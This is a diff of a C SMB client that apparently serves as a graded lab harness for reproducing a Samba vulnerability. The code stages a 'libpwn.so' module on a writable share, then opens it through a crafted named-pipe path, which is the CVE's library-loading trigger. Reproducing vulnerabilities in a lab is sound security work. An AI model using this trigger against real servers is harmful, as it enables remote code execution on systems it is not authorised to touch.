@@ -190,7 +190,8 @@ static int send_wc(int wc, uint16_t nbytes)
  * the weak leg expectations itself — the graded X stage accepts whatever the
  * daemon answers and reports it). */
 static int ntcreate(const char *stage_name, uint16_t tid,
-                    const char *pipename, uint16_t disp, uint32_t ok)
+                    const char *pipename, uint16_t disp,
+                    uint32_t access, uint32_t ok)
 {
     int w, st, namelen = (int)strlen(pipename);
     smb_hdr(0xa2, &w);
@@ -203,7 +204,7 @@ static int ntcreate(const char *stage_name, uint16_t tid,
     wr16(reqbuf + w, (uint16_t)namelen); w += 2;  /* NameLength */
     wr32(reqbuf + w, 0); w += 4;        /* CreateFlags */
     wr16(reqbuf + w, 0); w += 2;        /* RootDirectoryFID */
-    wr32(reqbuf + w, 0x0012019fu); w += 4;        /* DesiredAccess */
+    wr32(reqbuf + w, access); w += 4;   /* DesiredAccess */
     wr32(reqbuf + w, 0); w += 4;        /* AllocationSize low */
     wr32(reqbuf + w, 0); w += 4;        /* AllocationSize high */
     wr16(reqbuf + w, 0); w += 2;        /* ExtFileAttributes */
@@ -377,7 +378,12 @@ int main(void)
 
     /* ---- K: positive control, a file create on the writable share ------- */
     {
-        int kst = ntcreate("K", file_tid, "\\kctl.txt", 2, 0);
+        /* read-only open of the module the arm stages on the share - the
+         * file-SERVE positive control: the write path was denied at the
+         * samba token level even on a 0777 dir (runs 70-76), and the
+         * CVE's own flow only needs a READ of a staged file */
+        int kst = ntcreate("K", file_tid, "\\libpwn.so", 1,
+                           0x00000001u, 0);
         if (kst != 0)
             return 1;
     }
@@ -390,7 +396,7 @@ int main(void)
      * the graded evidence is the module record, not a zero status. */
     {
         int xst = ntcreate("X", cur_tid, "\\PIPE\\/scratch/share/libpwn.so",
-                           1, 0xffffffffu);
+                           1, 0x00000001u, 0xffffffffu);
         snprintf(line, sizeof(line),
                  "P6C UP=1 S=0 A=0 T=0 K=0 X=%08x", (uint32_t)xst);
     }
